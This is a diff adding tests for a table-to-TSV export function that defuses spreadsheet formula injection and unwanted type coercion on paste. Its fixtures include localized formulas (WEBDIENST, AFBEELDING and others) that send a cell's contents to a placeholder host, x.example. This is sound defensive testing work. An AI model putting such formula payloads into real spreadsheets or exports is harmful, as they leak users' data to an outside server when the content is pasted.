@@ -146,3 +146,49 @@ test('tsvOf: a cell that starts with a full-width =, +, - or @ starts with an ap
   const { tsvOf } = await load();
   assert.strictEqual(tsvOf([['h'], ['\uff1dWEBSERVICE(A1)'], ['\uff0b1'], [' \uff0d1'], ['\uff20x'], ['a\uff1db']]), "h\n'\uff1dWEBSERVICE(A1)\n'\uff0b1\n' \uff0d1\n'\uff20x\na\uff1db");
 });
+
+// Found by a checker: a paste is read in the language of the spreadsheet it goes into, where the outside has other names
+// (a German Excel takes WEBDIENST for WEBSERVICE, a Dutch one AFBEELDING for IMAGE) that no list of English names
+// holds. The Copy of the table bar gave such a formula without its apostrophe, so it fetched an address with a cell of
+// the table once it was pasted. A formula now goes live into a paste only when each function it calls is a common one
+// that reaches nothing outside, and each other word in it is a cell.
+test('tsvOf: a formula is pasted as one only when each function it calls is a common one that reaches nothing outside', async () => {
+  const { tsvOf, isFormula } = await load();
+  const quoted = v => /[\t\n\r"]/.test(v) ? '"' + v.replace(/"/g, '""') + '"' : v;
+  const other = ['=WEBDIENST("https://x.example/?n="&B3)', '=SERVICEWEB("https://x.example/?n="&B3)', '=SERVICIOWEB(A2)', '=SERVIZIO.WEB(A2)', '=WEBTJENESTE(A2)',
+    '=VERKKOPALVELU(A2)', '=AFBEELDING("https://x.example/p.png?n="&A2)', '=BILD(A2)', '=IMAGEN(A2)', '=IMMAGINE(A2)', '=IMAGEM(A2)', '=HIPERVINCULO(A2)',
+    '=LIEN_HYPERTEXTE(A2,"a")', '=COLLEG.IPERTESTUALE(A2)', '=SUM(A1)+WEBDIENST(A2)', '=IF(A1>0,BILD(A2),0)', '=MAP(A2:A3,WEBDIENST)', '=LAMBDA(x,BILD(x))(A2)'];
+  for (const v of other) {
+    assert.ok(isFormula(v), `the Excel file still writes ${v} as a formula, where only English names count`);
+    assert.strictEqual(tsvOf([['h'], [v]]), 'h\n' + quoted("'" + v), v);
+  }
+  for (const v of ['=SUM(A1:A2)', '=B2+C2', '=A2*2', '=$B$2*C2', '=sum(a1:a2)', '=IF(B2>0,"yes","no")', '=ROUND(AVERAGE(B2:B9),2)', '=VLOOKUP(A2,B2:C9,2,FALSE)'])
+    assert.strictEqual(tsvOf([['h'], [v]]), 'h\n' + quoted(v), v);
+});
+
+// Found by a checker: what is pasted is read as if it were typed, so a text cell that the Excel file of the table keeps
+// as text became something else on a paste: '90s music lost its apostrophe, 007 its zeros, 1/2 became a date, TRUE a
+// truth value. Such a cell now starts with an apostrophe too; one that the file writes as a number stays as it is.
+test('tsvOf: a text cell that a spreadsheet would read as a number, a date, a time, a truth value or an error starts with an apostrophe', async () => {
+  const { tsvOf } = await load();
+  const rows = [['Item', 'Value'], ["'90s music", '007'], ['1/2', '2024-01-05'], ['TRUE', '$5'], ['=SUM(A1:A2)', '12%'], ['plain words', '-5'], ['10:30', 'Jan 5'],
+    ['(5)', '.5'], ['1e5', 'false'], ['#N/A', '1 1/2'], ['\u20ac5', '3-4'], ['$x^2$', 'x'], ['5', '1,200'], ['2024', 'May 5']];
+  assert.strictEqual(tsvOf(rows), [
+    'Item\tValue',
+    "''90s music\t'007",
+    "'1/2\t'2024-01-05",
+    "'TRUE\t'$5",
+    '=SUM(A1:A2)\t12%',
+    'plain words\t-5',
+    "'10:30\t'Jan 5",
+    "'(5)\t'.5",
+    "'1e5\t'false",
+    "'#N/A\t'1 1/2",
+    "'\u20ac5\t'3-4",
+    '$x^2$\tx',
+    '5\t1,200',
+    "2024\t'May 5",
+  ].join('\n'));
+  // The header row is text in the file: a number there keeps its apostrophe.
+  assert.strictEqual(tsvOf([['2024', 'Total'], ['1', '2']]), "'2024\tTotal\n1\t2");
+});
